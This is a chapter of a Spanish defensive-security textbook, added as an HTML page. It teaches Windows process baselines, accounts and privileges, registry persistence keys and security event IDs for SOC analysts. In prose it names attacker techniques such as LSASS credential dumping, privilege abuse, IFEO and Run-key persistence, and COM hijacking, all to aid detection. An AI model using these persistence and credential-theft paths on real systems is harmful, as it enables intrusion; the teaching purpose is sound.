@@ -1,0 +1,1157 @@
+<!DOCTYPE html>
+<html lang="es" data-tema="claro">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Capítulo 9. Windows para defensores · Ciberseguridad defensiva: de cero a experto</title>
+<meta name="description" content="Ciberseguridad defensiva: de cero a experto: libro profesional y gratuito de ciberseguridad defensiva (Blue Team).">
+<link rel="icon" href="data:image/svg+xml,<svg xmlns=%22http://www.w3.org/2000/svg%22 viewBox=%220 0 100 100%22><text y=%22.9em%22 font-size=%2290%22>🛡️</text></svg>">
+<script src="../assets/js/tema.js"></script>
+<link rel="stylesheet" href="../assets/estilo.css">
+
+</head>
+<body>
+<div class="progreso"></div>
+
+<a class="saltar" href="#contenido">Saltar al contenido</a>
+<header class="barra">
+  <button class="btn-menu" aria-label="Abrir índice" onclick="document.querySelector('.indice')?.classList.toggle('abierto')">☰</button>
+  <a class="marca" href="../index.html"><span class="escudo">🛡️</span><span class="nombre-largo">Ciberseguridad defensiva</span></a>
+  <nav aria-label="Principal">
+    <a href="../index.html">Inicio</a>
+    <a href="../libro/index.html" class="activo">Libro</a>
+    <a href="../videos.html">Vídeos</a>
+    <a href="../interactivos.html">Interactivos</a>
+    <a href="../practica.html">Ponte a prueba</a>
+  </nav>
+  <button class="btn-tema" type="button">🌙 Oscuro</button>
+</header>
+<div class="libro">
+  <aside class="indice" aria-label="Índice del libro"><h4>Introducción</h4><a href="00-prologo.html">Prólogo: cómo usar este libro</a><h4>Parte I — Fundamentos</h4><a href="01-ciberseguridad-defensiva.html">1. Qué es la ciberseguridad defensiva</a><a href="02-como-funciona-un-ordenador.html">2. Cómo funciona un ordenador (visto por un defensor)</a><a href="03-redes-desde-cero.html">3. Redes desde cero</a><a href="04-criptografia.html">4. Criptografía práctica</a><a href="05-amenazas-y-marcos.html">5. Amenazas, atacantes y marcos de referencia</a><a href="06-laboratorio.html">6. Tu laboratorio de prácticas</a><h4>Parte II — Sistemas</h4><a href="07-linux-para-defensores.html">7. Linux para defensores</a><a href="08-bastionado-linux.html">8. Bastionado y monitorización de Linux</a><a href="09-windows-para-defensores.html" class="activo" aria-current="page">9. Windows para defensores</a><a href="10-bastionado-windows.html">10. Bastionado de Windows</a><a href="11-active-directory-fundamentos.html">11. Active Directory: fundamentos</a><a href="12-active-directory-ataques-defensa.html">12. Active Directory: ataques y defensa</a><h4>Parte III — Redes y telecomunicaciones</h4><a href="13-arquitectura-red-segura.html">13. Arquitectura de red segura</a><a href="14-monitorizacion-red.html">14. Monitorización de red: tcpdump, Wireshark, Zeek y Suricata</a><a href="15-wifi-vpn-acceso-remoto.html">15. Wi-Fi, VPN y acceso remoto</a><a href="16-telecomunicaciones.html">16. Telecomunicaciones: operadores, VoIP, móvil, BGP, DNS y OT</a><a href="17-web-correo-phishing.html">17. Seguridad web, correo electrónico y phishing</a><h4>Parte IV — Cloud</h4><a href="18-fundamentos-cloud.html">18. Fundamentos de seguridad en la nube</a><a href="19-aws.html">19. Seguridad en AWS</a><a href="20-azure-entra-id.html">20. Azure y Microsoft Entra ID</a><a href="21-microsoft-365.html">21. Microsoft 365: Exchange Online, SharePoint, OneDrive y Teams</a><a href="22-gcp-kubernetes-devsecops.html">22. Google Cloud, contenedores, Kubernetes y DevSecOps</a><h4>Parte V — Inteligencia artificial</h4><a href="23-seguridad-ia-llm.html">23. Seguridad de la inteligencia artificial y los LLM</a><a href="24-ia-para-defensores.html">24. La IA al servicio del defensor: Claude, GPT y compañía</a><h4>Parte VI — Operaciones de seguridad</h4><a href="25-logs-siem.html">25. Logs y SIEM: recoger, normalizar, consultar</a><a href="26-ingenieria-deteccion.html">26. Ingeniería de detección: Sigma, detection-as-code y cobertura ATT&amp;CK</a><a href="27-edr-xdr.html">27. EDR, XDR y protección del endpoint</a><a href="28-respuesta-incidentes.html">28. Respuesta a incidentes y operación del SOC</a><a href="29-forense-digital.html">29. Análisis forense digital</a><a href="30-threat-hunting-cti.html">30. Threat hunting e inteligencia de amenazas (CTI)</a><a href="31-analisis-malware.html">31. Análisis de malware para defensores</a><a href="32-gestion-vulnerabilidades.html">32. Gestión de vulnerabilidades y exposición</a><h4>Parte VII — Gobierno y resiliencia</h4><a href="33-identidad-zero-trust-pam.html">33. Identidad, Zero Trust y gestión de accesos privilegiados (PAM)</a><a href="34-backup-ransomware-continuidad.html">34. Copias de seguridad, ransomware y continuidad de negocio</a><a href="35-grc-cumplimiento.html">35. Gobierno, riesgo y cumplimiento (GRC)</a><h4>Parte VIII — Carrera</h4><a href="36-carrera-certificaciones.html">36. Carrera profesional y certificaciones</a><a href="37-proyectos-integradores.html">37. Proyectos integradores: del laboratorio al mundo real</a><h4>Apéndices</h4><a href="A-chuleta-comandos.html">A. Chuleta de comandos del defensor</a><a href="B-event-ids.html">B. Event IDs y fuentes de registro clave</a><a href="C-puertos-protocolos.html">C. Puertos y protocolos</a><a href="D-glosario.html">D. Glosario</a><a href="E-recursos.html">E. Recursos y bibliografía</a></aside>
+  <main class="contenido" id="contenido">
+    <div class="chip">Parte II — Sistemas</div>
+    <h1 id="capitulo-9-windows-para-defensores">Capítulo 9. Windows para defensores</h1><div class="complemento">
+    <a class="btn secundario" href="../videos.html#donde-mirar">🎬 Vídeo: Linux y Windows, dónde mirar</a>
+    <a class="btn secundario" href="../practica.html#09-windows-para-defensores">🧠 Tarjetas de repaso (7)</a>
+  </div>
+<p class="meta"><strong>Nivel:</strong> 🟢 Principiante → 🟡 Intermedio · <strong>Tiempo estimado:</strong> 10 horas · <strong>Certificaciones relacionadas:</strong> CompTIA A+, Security+, CySA+, BTL1, SC-200, GCIH, GCFE</p>
+<h2 id="lo-que-aprenderas">Lo que aprenderás</h2>
+<ul>
+<li>Los <strong>procesos normales</strong> de Windows y cómo reconocer a un impostor («conocer lo normal para encontrar el mal»).</li>
+<li><strong>Cuentas, SID, tokens, niveles de integridad y UAC</strong>.</li>
+<li>El <strong>Registro</strong>: estructura y claves que todo analista debe conocer.</li>
+<li>Los <strong>registros de eventos</strong> (Security, System, PowerShell, Sysmon) y los <strong>Event IDs</strong> imprescindibles.</li>
+<li><strong>PowerShell</strong> para defensores: consultar eventos, procesos, servicios, tareas, red.</li>
+<li>Las herramientas <strong>Sysinternals</strong>: Process Explorer, Autoruns, Procmon, TCPView, Sigcheck.</li>
+<li><strong>LOLBins</strong>: cómo los atacantes usan las herramientas del propio Windows.</li>
+</ul>
+<blockquote class="clave">
+<p>📌 <strong>Clave.</strong> Alrededor del 70 % de los equipos de escritorio del mundo y la inmensa mayoría de las redes corporativas giran en torno a <strong>Windows y Active Directory</strong>. Es, con diferencia, el terreno donde más trabajará un analista SOC.</p>
+</blockquote>
+<hr>
+<h2 id="91-conoce-lo-normal-para-encontrar-el-mal">9.1 «Conoce lo normal para encontrar el mal»</h2>
+<p>Este lema (popularizado por el póster <em>Hunt Evil</em> de SANS) resume la técnica más útil del analista: si sabes <strong>cómo es un sistema sano</strong>, lo anómalo salta a la vista.</p>
+<h3 id="el-arbol-de-procesos-normal-de-windows">El árbol de procesos normal de Windows</h3>
+<figure><img src="img/windows-procesos-normales.svg" alt="Procesos legítimos de Windows y sus padres" loading="lazy"><figcaption class="pie">Procesos legítimos de Windows y sus padres</figcaption></figure>
+<div class="tabla"><table>
+<thead>
+<tr>
+<th>Proceso</th>
+<th>Ruta legítima</th>
+<th>Padre normal</th>
+<th>Instancias</th>
+<th>Usuario</th>
+<th>Señales de alarma</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><strong>System</strong> (PID 4)</td>
+<td>— (kernel)</td>
+<td>Ninguno (PID 0)</td>
+<td>1</td>
+<td>SYSTEM</td>
+<td>—</td>
+</tr>
+<tr>
+<td><strong>smss.exe</strong></td>
+<td><code>C:\Windows\System32</code></td>
+<td>System</td>
+<td>1 (+ hijos temporales por sesión)</td>
+<td>SYSTEM</td>
+<td>Otra ruta, más instancias persistentes</td>
+</tr>
+<tr>
+<td><strong>csrss.exe</strong></td>
+<td><code>C:\Windows\System32</code></td>
+<td>smss.exe (que termina) → aparece «sin padre»</td>
+<td>1 por sesión (2+)</td>
+<td>SYSTEM</td>
+<td>Ruta distinta, nombre parecido (<code>cssrs.exe</code>)</td>
+</tr>
+<tr>
+<td><strong>wininit.exe</strong></td>
+<td><code>C:\Windows\System32</code></td>
+<td>smss.exe (termina)</td>
+<td>1</td>
+<td>SYSTEM</td>
+<td>Más de una instancia</td>
+</tr>
+<tr>
+<td><strong>winlogon.exe</strong></td>
+<td><code>C:\Windows\System32</code></td>
+<td>smss.exe (termina)</td>
+<td>1 por sesión</td>
+<td>SYSTEM</td>
+<td>Claves <code>Userinit</code>/<code>Shell</code> del registro modificadas</td>
+</tr>
+<tr>
+<td><strong>services.exe</strong></td>
+<td><code>C:\Windows\System32</code></td>
+<td>wininit.exe</td>
+<td><strong>1</strong></td>
+<td>SYSTEM</td>
+<td>Más de uno, otro padre</td>
+</tr>
+<tr>
+<td><strong>lsass.exe</strong></td>
+<td><code>C:\Windows\System32</code></td>
+<td>wininit.exe</td>
+<td><strong>1</strong></td>
+<td>SYSTEM</td>
+<td>Más de uno, otro padre, <strong>procesos que lo abren</strong> (volcado de credenciales)</td>
+</tr>
+<tr>
+<td><strong>svchost.exe</strong></td>
+<td><code>C:\Windows\System32</code></td>
+<td><strong>services.exe</strong></td>
+<td>Muchas</td>
+<td>SYSTEM, LOCAL SERVICE, NETWORK SERVICE, usuario</td>
+<td>Padre distinto de services.exe; sin <code>-k</code>; ruta distinta; usuario raro</td>
+</tr>
+<tr>
+<td><strong>lsaiso.exe</strong></td>
+<td><code>C:\Windows\System32</code></td>
+<td>wininit.exe</td>
+<td>0–1 (solo con Credential Guard)</td>
+<td>SYSTEM</td>
+<td>—</td>
+</tr>
+<tr>
+<td><strong>RuntimeBroker.exe</strong>, <strong>taskhostw.exe</strong></td>
+<td><code>C:\Windows\System32</code></td>
+<td>svchost.exe</td>
+<td>Varias</td>
+<td>Usuario</td>
+<td>—</td>
+</tr>
+<tr>
+<td><strong>userinit.exe</strong></td>
+<td><code>C:\Windows\System32</code></td>
+<td>winlogon.exe (termina tras lanzar explorer)</td>
+<td>0 normalmente</td>
+<td>Usuario</td>
+<td>Sigue ejecutándose</td>
+</tr>
+<tr>
+<td><strong>explorer.exe</strong></td>
+<td><code>C:\Windows</code></td>
+<td>userinit.exe (termina) → «sin padre»</td>
+<td>1 por usuario</td>
+<td>Usuario</td>
+<td>Ruta distinta (<code>C:\Windows\System32\explorer.exe</code> o <code>%TEMP%</code>), conexiones de red raras</td>
+</tr>
+</tbody></table></div>
+<blockquote class="deteccion">
+<p>🔍 <strong>Detección — técnicas de impostores.</strong></p>
+<ul>
+<li><strong>Masquerading</strong> (T1036): nombres casi iguales (<code>scvhost.exe</code>, <code>lsasss.exe</code>, <code>svch0st.exe</code>) o nombre correcto en <strong>ruta incorrecta</strong> (<code>C:\Users\Public\svchost.exe</code>).</li>
+<li><strong>Process injection / hollowing</strong> (T1055): un proceso legítimo (<code>svchost.exe</code>, <code>rundll32.exe</code>) con memoria inyectada. Se detecta por comportamiento (conexiones de red raras, hilos en memoria no respaldada por fichero) con EDR o forense de memoria.</li>
+<li><strong>PPID spoofing</strong> (T1134.004): falsificar el padre aparente. Sysmon y EDR modernos registran el padre real en muchos casos.</li>
+</ul>
+</blockquote>
+<hr>
+<h2 id="92-cuentas-sid-tokens-y-uac">9.2 Cuentas, SID, tokens y UAC</h2>
+<h3 id="tipos-de-cuentas">Tipos de cuentas</h3>
+<div class="tabla"><table>
+<thead>
+<tr>
+<th>Cuenta</th>
+<th>Descripción</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><strong>Administrator</strong> (RID 500)</td>
+<td>Administrador local integrado (desactivado por defecto en clientes)</td>
+</tr>
+<tr>
+<td><strong>Guest</strong> (RID 501)</td>
+<td>Invitado (desactivado)</td>
+</tr>
+<tr>
+<td><strong>SYSTEM</strong> (<code>S-1-5-18</code>)</td>
+<td>Cuenta del sistema operativo: <strong>más poder que un administrador</strong> en el equipo local</td>
+</tr>
+<tr>
+<td><strong>LOCAL SERVICE</strong> (<code>S-1-5-19</code>) / <strong>NETWORK SERVICE</strong> (<code>S-1-5-20</code>)</td>
+<td>Cuentas de servicio con pocos privilegios</td>
+</tr>
+<tr>
+<td>Usuarios locales</td>
+<td>En la base de datos <strong>SAM</strong> del equipo</td>
+</tr>
+<tr>
+<td>Usuarios de dominio</td>
+<td>En <strong>Active Directory</strong> (cap. 11)</td>
+</tr>
+<tr>
+<td>Cuentas de servicio administradas (<strong>gMSA</strong>, <strong>dMSA</strong>)</td>
+<td>Contraseñas automáticas largas gestionadas por AD</td>
+</tr>
+</tbody></table></div>
+<h3 id="sid">SID</h3>
+<p>Cada cuenta y grupo tiene un <strong>SID</strong> (<em>Security Identifier</em>) único: <code>S-1-5-21-3623811015-3361044348-30300820-1013</code>. La parte final es el <strong>RID</strong>: <code>500</code> = administrador, <code>512</code> = <em>Domain Admins</em>, <code>513</code> = <em>Domain Users</em>, <code>519</code> = <em>Enterprise Admins</em>, <code>1000+</code> = cuentas creadas.</p>
+<pre><code class="hljs lang-powershell"><span class="hljs-built_in">PS</span> C:\&gt; whoami /user /groups /priv
+<span class="hljs-built_in">PS</span> C:\&gt; <span class="hljs-built_in">Get-LocalUser</span> | <span class="hljs-built_in">Select</span> Name,Enabled,LastLogon
+<span class="hljs-built_in">PS</span> C:\&gt; <span class="hljs-built_in">Get-LocalGroupMember</span> Administrators</code></pre>
+<h3 id="tokens-de-acceso-y-privilegios">Tokens de acceso y privilegios</h3>
+<p>Al iniciar sesión, Windows crea un <strong>token de acceso</strong> con tu SID, tus grupos y tus <strong>privilegios</strong>. Cada proceso que lanzas hereda una copia. Algunos privilegios son peligrosos en malas manos:</p>
+<div class="tabla"><table>
+<thead>
+<tr>
+<th>Privilegio</th>
+<th>Permite</th>
+<th>Abuso típico</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>SeDebugPrivilege</code></td>
+<td>Abrir y depurar cualquier proceso</td>
+<td>Leer la memoria de <strong>LSASS</strong> (Mimikatz)</td>
+</tr>
+<tr>
+<td><code>SeImpersonatePrivilege</code></td>
+<td>Suplantar tokens de clientes</td>
+<td>Escalada a SYSTEM desde cuentas de servicio (familia de ataques «Potato»)</td>
+</tr>
+<tr>
+<td><code>SeBackupPrivilege</code> / <code>SeRestorePrivilege</code></td>
+<td>Leer/escribir cualquier fichero ignorando permisos</td>
+<td>Copiar <code>SAM</code>, <code>SYSTEM</code>, <code>NTDS.dit</code></td>
+</tr>
+<tr>
+<td><code>SeTakeOwnershipPrivilege</code></td>
+<td>Tomar posesión de objetos</td>
+<td>Modificar ficheros protegidos</td>
+</tr>
+<tr>
+<td><code>SeLoadDriverPrivilege</code></td>
+<td>Cargar drivers</td>
+<td>BYOVD</td>
+</tr>
+</tbody></table></div>
+<h3 id="niveles-de-integridad-y-uac">Niveles de integridad y UAC</h3>
+<p>Windows etiqueta procesos y objetos con un <strong>nivel de integridad</strong> (<em>Mandatory Integrity Control</em>): <strong>Bajo</strong> (navegador en modo protegido), <strong>Medio</strong> (usuario estándar), <strong>Alto</strong> (administrador elevado), <strong>Sistema</strong>. Un proceso no puede escribir en objetos de nivel superior.</p>
+<p><strong>UAC</strong> (<em>User Account Control</em>): aunque seas administrador, tus programas se ejecutan con un token <strong>filtrado</strong> de integridad media; para usar el poder de administrador hay que <strong>elevar</strong> (la ventana «¿Quieres permitir que esta aplicación haga cambios?»).</p>
+<blockquote class="aviso">
+<p>⚠️ <strong>Cuidado.</strong> UAC <strong>no es un límite de seguridad</strong> según Microsoft: existen decenas de técnicas de <em>UAC bypass</em> (T1548.002). La defensa real es que los usuarios <strong>no sean administradores locales</strong> (y, si hace falta elevar, usar LAPS o soluciones de gestión de privilegios en el endpoint, cap. 10 y 33).</p>
+</blockquote>
+<hr>
+<h2 id="93-el-registro-de-windows">9.3 El Registro de Windows</h2>
+<p>El <strong>Registro</strong> es la gran base de datos jerárquica de configuración de Windows. Para un defensor es esencial: allí viven la <strong>persistencia</strong>, la configuración de seguridad y muchos <strong>artefactos forenses</strong>.</p>
+<div class="tabla"><table>
+<thead>
+<tr>
+<th>Clave raíz</th>
+<th>Contenido</th>
+<th>Fichero en disco</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><strong>HKLM</strong> (<code>HKEY_LOCAL_MACHINE</code>)</td>
+<td>Configuración del equipo</td>
+<td><code>C:\Windows\System32\config\SYSTEM</code>, <code>SOFTWARE</code>, <code>SAM</code>, <code>SECURITY</code></td>
+</tr>
+<tr>
+<td><strong>HKCU</strong> (<code>HKEY_CURRENT_USER</code>)</td>
+<td>Configuración del usuario actual</td>
+<td><code>C:\Users\&lt;usuario&gt;\NTUSER.DAT</code></td>
+</tr>
+<tr>
+<td><strong>HKU</strong> (<code>HKEY_USERS</code>)</td>
+<td>Todos los perfiles cargados</td>
+<td></td>
+</tr>
+<tr>
+<td><strong>HKCR</strong></td>
+<td>Asociaciones de ficheros, COM</td>
+<td>Combinación de HKLM y HKCU <code>\Software\Classes</code> (<code>UsrClass.dat</code>)</td>
+</tr>
+<tr>
+<td><strong>HKCC</strong></td>
+<td>Perfil de hardware actual</td>
+<td></td>
+</tr>
+</tbody></table></div>
+<h3 id="claves-de-persistencia-que-debes-saber-de-memoria">Claves de persistencia que debes saber de memoria</h3>
+<div class="tabla"><table>
+<thead>
+<tr>
+<th>Clave</th>
+<th>Para qué la usan</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>HKLM\Software\Microsoft\Windows\CurrentVersion\Run</code> y <code>RunOnce</code></td>
+<td>Programas al iniciar (todos los usuarios)</td>
+</tr>
+<tr>
+<td><code>HKCU\Software\Microsoft\Windows\CurrentVersion\Run</code> y <code>RunOnce</code></td>
+<td>Programas al iniciar (usuario; <strong>no requiere admin</strong>)</td>
+</tr>
+<tr>
+<td><code>HKLM\Software\Microsoft\Windows NT\CurrentVersion\Winlogon</code> (<code>Userinit</code>, <code>Shell</code>)</td>
+<td>Lo que se ejecuta al iniciar sesión</td>
+</tr>
+<tr>
+<td><code>HKLM\System\CurrentControlSet\Services\</code></td>
+<td><strong>Servicios</strong> y drivers</td>
+</tr>
+<tr>
+<td><code>HKLM\Software\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\&lt;exe&gt;</code> (<code>Debugger</code>)</td>
+<td>Secuestrar la ejecución de un programa (p. ej., <code>sethc.exe</code> → cmd en la pantalla de login)</td>
+</tr>
+<tr>
+<td><code>HKLM\Software\Microsoft\Windows NT\CurrentVersion\Windows</code> (<code>AppInit_DLLs</code>)</td>
+<td>Cargar DLL en procesos</td>
+</tr>
+<tr>
+<td><code>HKCU\Software\Classes\CLSID\...</code></td>
+<td><strong>COM hijacking</strong></td>
+</tr>
+<tr>
+<td><code>HKLM\System\CurrentControlSet\Control\Lsa</code> (<code>Security Packages</code>, <code>Notification Packages</code>)</td>
+<td>DLL cargadas por LSASS (robo de contraseñas)</td>
+</tr>
+<tr>
+<td>Carpeta <em>Inicio</em>: <code>%APPDATA%\Microsoft\Windows\Start Menu\Programs\Startup</code></td>
+<td>Accesos directos que se ejecutan al iniciar sesión</td>
+</tr>
+</tbody></table></div>
+<pre><code class="hljs lang-powershell"><span class="hljs-built_in">PS</span> C:\&gt; <span class="hljs-built_in">Get-ItemProperty</span> HKLM:\Software\Microsoft\Windows\CurrentVersion\Run
+<span class="hljs-built_in">PS</span> C:\&gt; <span class="hljs-built_in">Get-ItemProperty</span> HKCU:\Software\Microsoft\Windows\CurrentVersion\Run
+<span class="hljs-built_in">PS</span> C:\&gt; reg query <span class="hljs-string">&quot;HKLM\Software\Microsoft\Windows NT\CurrentVersion\Winlogon&quot;</span> /v Shell</code></pre>
+<blockquote class="analogia">
+<p>💡 <strong>Mejor que revisar claves a mano:</strong> <strong>Autoruns</strong> de Sysinternals enumera <strong>todos</strong> los puntos de autoarranque conocidos (cientos), verifica firmas y consulta VirusTotal. Es la herramienta número uno para buscar persistencia (sección 9.7).</p>
+</blockquote>
+<hr>
+<h2 id="94-los-registros-de-eventos-event-logs">9.4 Los registros de eventos (Event Logs)</h2>
+<p>Windows registra eventos en ficheros <code>.evtx</code> en <code>C:\Windows\System32\winevt\Logs\</code>. Se consultan con el <strong>Visor de eventos</strong> (<code>eventvwr.msc</code>), con PowerShell (<code>Get-WinEvent</code>) o, en una empresa, en el <strong>SIEM</strong>.</p>
+<div class="tabla"><table>
+<thead>
+<tr>
+<th>Registro</th>
+<th>Contenido</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><strong>Security</strong></td>
+<td>Autenticación, gestión de cuentas, accesos a objetos, cambios de políticas, creación de procesos (si se audita). <strong>Solo lo escribe LSASS</strong></td>
+</tr>
+<tr>
+<td><strong>System</strong></td>
+<td>Servicios, drivers, arranques/apagados</td>
+</tr>
+<tr>
+<td><strong>Application</strong></td>
+<td>Aplicaciones</td>
+</tr>
+<tr>
+<td><strong>Microsoft-Windows-Sysmon/Operational</strong></td>
+<td>Sysmon (si está instalado)</td>
+</tr>
+<tr>
+<td><strong>Microsoft-Windows-PowerShell/Operational</strong></td>
+<td>Bloques de script de PowerShell (4104)</td>
+</tr>
+<tr>
+<td><strong>Microsoft-Windows-TaskScheduler/Operational</strong></td>
+<td>Tareas programadas</td>
+</tr>
+<tr>
+<td><strong>Microsoft-Windows-Windows Defender/Operational</strong></td>
+<td>Detecciones del antivirus</td>
+</tr>
+<tr>
+<td><strong>Microsoft-Windows-TerminalServices-</strong>*</td>
+<td>Sesiones RDP</td>
+</tr>
+<tr>
+<td><strong>Microsoft-Windows-WMI-Activity/Operational</strong></td>
+<td>Actividad WMI (suscripciones persistentes)</td>
+</tr>
+<tr>
+<td><strong>Microsoft-Windows-Bits-Client/Operational</strong></td>
+<td>Transferencias BITS (descargas encubiertas)</td>
+</tr>
+</tbody></table></div>
+<h3 id="los-event-ids-imprescindibles">Los Event IDs imprescindibles</h3>
+<p>Esta tabla es la que más vas a consultar en tu carrera (versión ampliada en el <strong>Apéndice B</strong>):</p>
+<div class="tabla"><table>
+<thead>
+<tr>
+<th>ID</th>
+<th>Registro</th>
+<th>Significado</th>
+<th>Por qué importa</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><strong>4624</strong></td>
+<td>Security</td>
+<td>Inicio de sesión <strong>correcto</strong></td>
+<td>Quién entró, cómo (tipo de logon), desde dónde</td>
+</tr>
+<tr>
+<td><strong>4625</strong></td>
+<td>Security</td>
+<td>Inicio de sesión <strong>fallido</strong></td>
+<td>Fuerza bruta, <em>password spraying</em></td>
+</tr>
+<tr>
+<td><strong>4634 / 4647</strong></td>
+<td>Security</td>
+<td>Cierre de sesión</td>
+<td>Duración de sesiones</td>
+</tr>
+<tr>
+<td><strong>4648</strong></td>
+<td>Security</td>
+<td>Inicio de sesión con <strong>credenciales explícitas</strong> (<code>runas</code>, conexiones con otra cuenta)</td>
+<td>Movimiento lateral</td>
+</tr>
+<tr>
+<td><strong>4672</strong></td>
+<td>Security</td>
+<td><strong>Privilegios especiales</strong> asignados al iniciar sesión (cuenta administrativa)</td>
+<td>Uso de cuentas privilegiadas</td>
+</tr>
+<tr>
+<td><strong>4688</strong></td>
+<td>Security</td>
+<td><strong>Creación de proceso</strong> (con línea de comandos si se activa)</td>
+<td>Ejecución</td>
+</tr>
+<tr>
+<td><strong>4697</strong> / <strong>7045</strong></td>
+<td>Security / System</td>
+<td><strong>Servicio instalado</strong></td>
+<td>Persistencia, PsExec</td>
+</tr>
+<tr>
+<td><strong>4698 / 4702</strong></td>
+<td>Security</td>
+<td><strong>Tarea programada</strong> creada / modificada</td>
+<td>Persistencia</td>
+</tr>
+<tr>
+<td><strong>4720</strong></td>
+<td>Security</td>
+<td>Cuenta de usuario <strong>creada</strong></td>
+<td>Persistencia</td>
+</tr>
+<tr>
+<td><strong>4722 / 4725 / 4726</strong></td>
+<td>Security</td>
+<td>Cuenta habilitada / deshabilitada / eliminada</td>
+<td></td>
+</tr>
+<tr>
+<td><strong>4728 / 4732 / 4756</strong></td>
+<td>Security</td>
+<td>Miembro añadido a grupo global / local / universal <strong>de seguridad</strong></td>
+<td>¡Alguien añadido a <em>Domain Admins</em> o <em>Administradores</em>!</td>
+</tr>
+<tr>
+<td><strong>4738</strong></td>
+<td>Security</td>
+<td>Cuenta modificada</td>
+<td></td>
+</tr>
+<tr>
+<td><strong>4740</strong></td>
+<td>Security</td>
+<td>Cuenta <strong>bloqueada</strong></td>
+<td>Fuerza bruta</td>
+</tr>
+<tr>
+<td><strong>4768</strong></td>
+<td>Security (DC)</td>
+<td>Solicitud de <strong>TGT Kerberos</strong></td>
+<td>Autenticación en el dominio; AS-REP roasting</td>
+</tr>
+<tr>
+<td><strong>4769</strong></td>
+<td>Security (DC)</td>
+<td>Solicitud de <strong>ticket de servicio</strong> (TGS)</td>
+<td><strong>Kerberoasting</strong> (cifrado RC4 <code>0x17</code>)</td>
+</tr>
+<tr>
+<td><strong>4771</strong></td>
+<td>Security (DC)</td>
+<td>Preautenticación Kerberos fallida</td>
+<td>Fuerza bruta contra Kerberos</td>
+</tr>
+<tr>
+<td><strong>4776</strong></td>
+<td>Security</td>
+<td>Validación de credenciales <strong>NTLM</strong></td>
+<td>Fuerza bruta NTLM, pass-the-hash</td>
+</tr>
+<tr>
+<td><strong>4662</strong></td>
+<td>Security (DC)</td>
+<td>Operación sobre un objeto de AD</td>
+<td><strong>DCSync</strong> (con GUID de replicación)</td>
+</tr>
+<tr>
+<td><strong>5140 / 5145</strong></td>
+<td>Security</td>
+<td>Acceso a recurso compartido (y a fichero concreto)</td>
+<td>Movimiento lateral, ransomware recorriendo recursos</td>
+</tr>
+<tr>
+<td><strong>1102</strong></td>
+<td>Security</td>
+<td><strong>Registro de auditoría borrado</strong></td>
+<td>¡Antiforense! Siempre investigar</td>
+</tr>
+<tr>
+<td><strong>104</strong></td>
+<td>System</td>
+<td>Un registro (no Security) borrado</td>
+<td>Antiforense</td>
+</tr>
+<tr>
+<td><strong>4104</strong></td>
+<td>PowerShell/Operational</td>
+<td><strong>Bloque de script</strong> ejecutado</td>
+<td>Ver el código PowerShell real, incluso desofuscado</td>
+</tr>
+<tr>
+<td><strong>4103</strong></td>
+<td>PowerShell/Operational</td>
+<td>Registro de módulos / <em>pipeline</em></td>
+<td></td>
+</tr>
+<tr>
+<td><strong>1116 / 1117</strong></td>
+<td>Defender/Operational</td>
+<td>Malware detectado / acción tomada</td>
+<td></td>
+</tr>
+<tr>
+<td><strong>5001</strong></td>
+<td>Defender/Operational</td>
+<td>Protección en tiempo real <strong>desactivada</strong></td>
+<td>Evasión de defensas</td>
+</tr>
+</tbody></table></div>
+<h3 id="tipos-de-inicio-de-sesion-logon-type-en-el-46244625">Tipos de inicio de sesión (Logon Type) en el 4624/4625</h3>
+<div class="tabla"><table>
+<thead>
+<tr>
+<th>Tipo</th>
+<th>Nombre</th>
+<th>Ejemplo</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><strong>2</strong></td>
+<td>Interactive</td>
+<td>En la consola física (o <code>runas</code>)</td>
+</tr>
+<tr>
+<td><strong>3</strong></td>
+<td>Network</td>
+<td>Acceso a recurso compartido SMB, la mayoría de accesos remotos (incluido PsExec, WMI)</td>
+</tr>
+<tr>
+<td><strong>4</strong></td>
+<td>Batch</td>
+<td>Tareas programadas</td>
+</tr>
+<tr>
+<td><strong>5</strong></td>
+<td>Service</td>
+<td>Arranque de servicios</td>
+</tr>
+<tr>
+<td><strong>7</strong></td>
+<td>Unlock</td>
+<td>Desbloqueo de la pantalla</td>
+</tr>
+<tr>
+<td><strong>8</strong></td>
+<td>NetworkCleartext</td>
+<td>Credenciales en claro por la red (IIS Basic, PowerShell con CredSSP)</td>
+</tr>
+<tr>
+<td><strong>9</strong></td>
+<td>NewCredentials</td>
+<td><code>runas /netonly</code> (típico también de herramientas de ataque)</td>
+</tr>
+<tr>
+<td><strong>10</strong></td>
+<td>RemoteInteractive</td>
+<td><strong>RDP</strong></td>
+</tr>
+<tr>
+<td><strong>11</strong></td>
+<td>CachedInteractive</td>
+<td>Con credenciales en caché (portátil sin conexión al DC)</td>
+</tr>
+</tbody></table></div>
+<blockquote class="analogia">
+<p>💡 <strong>Analogía.</strong> El evento 4624 es la <strong>tarjeta de fichar</strong>: dice quién entró, a qué hora, por qué puerta (tipo de logon) y desde qué edificio (IP/equipo de origen). El 4625 es el torno que pita porque la tarjeta no vale. Muchos pitidos seguidos desde la misma puerta = alguien probando tarjetas.</p>
+</blockquote>
+<h3 id="codigos-de-fallo-del-4625-campo-statussubstatus">Códigos de fallo del 4625 (campo <em>Status/SubStatus</em>)</h3>
+<div class="tabla"><table>
+<thead>
+<tr>
+<th>Código</th>
+<th>Significado</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>0xC000006A</code></td>
+<td>Contraseña incorrecta (el usuario existe)</td>
+</tr>
+<tr>
+<td><code>0xC0000064</code></td>
+<td>El usuario <strong>no existe</strong></td>
+</tr>
+<tr>
+<td><code>0xC0000234</code></td>
+<td>Cuenta bloqueada</td>
+</tr>
+<tr>
+<td><code>0xC0000072</code></td>
+<td>Cuenta deshabilitada</td>
+</tr>
+<tr>
+<td><code>0xC000006F</code></td>
+<td>Fuera del horario permitido</td>
+</tr>
+<tr>
+<td><code>0xC0000071</code></td>
+<td>Contraseña caducada</td>
+</tr>
+<tr>
+<td><code>0xC0000193</code></td>
+<td>Cuenta caducada</td>
+</tr>
+<tr>
+<td><code>0xC0000133</code></td>
+<td>Diferencia de hora con el DC</td>
+</tr>
+</tbody></table></div>
